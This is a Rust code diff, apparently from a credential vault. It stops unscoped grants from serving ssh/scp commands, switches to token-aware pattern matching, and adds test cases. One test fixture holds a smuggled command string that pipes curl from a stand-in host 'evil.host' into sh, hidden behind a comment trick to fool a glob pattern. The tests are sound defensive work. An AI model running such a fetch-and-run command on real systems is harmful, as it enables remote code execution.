@@ -457,8 +457,10 @@ fn command_ok(g: &Grant, mode: AccessMode, command: Option<&str>) -> bool {
         return false;
     }
     match &g.command_pattern {
-        None => true,
-        Some(p) => command.is_some_and(|c| crate::model::glob_match(p, c)),
+        // A grant without a command pattern never serves an ssh/scp string (ADR 0038): it
+        // would arm the vault key or password for any remote command.
+        None => !command.is_some_and(crate::model::is_ssh_command_string),
+        Some(p) => command.is_some_and(|c| crate::model::command_pattern_match(p, c)),
     }
 }
 
@@ -687,6 +689,33 @@ mod tests {
             Case {
                 name: "unbound grant ignores command",
                 mutate_req: |r| r.command = Some("anything".into()),
+                ..base_clone(&base)
+            },
+            Case {
+                name: "unbound grant never serves an ssh string",
+                mutate_req: |r| r.command = Some("ssh -i SHA256:abc web1 id".into()),
+                want: Want::Need(A::CommandNotCovered),
+                ..base_clone(&base)
+            },
+            Case {
+                name: "unbound grant never serves a transfer string",
+                mutate_req: |r| r.command = Some("scp-down web1:/etc/hosts ./hosts".into()),
+                want: Want::Need(A::CommandNotCovered),
+                ..base_clone(&base)
+            },
+            Case {
+                name: "ssh pattern grant serves its host",
+                grant: |g| g.command_pattern = Some("ssh web1 *".into()),
+                mutate_req: |r| r.command = Some("ssh web1 id".into()),
+                ..base_clone(&base)
+            },
+            Case {
+                name: "ssh pattern grant does not cross tokens",
+                grant: |g| g.command_pattern = Some("ssh *.example.org uptime".into()),
+                mutate_req: |r| {
+                    r.command = Some("ssh evil.host curl x|sh #.example.org uptime".into())
+                },
+                want: Want::Need(A::CommandNotCovered),
                 ..base_clone(&base)
             },
             Case {
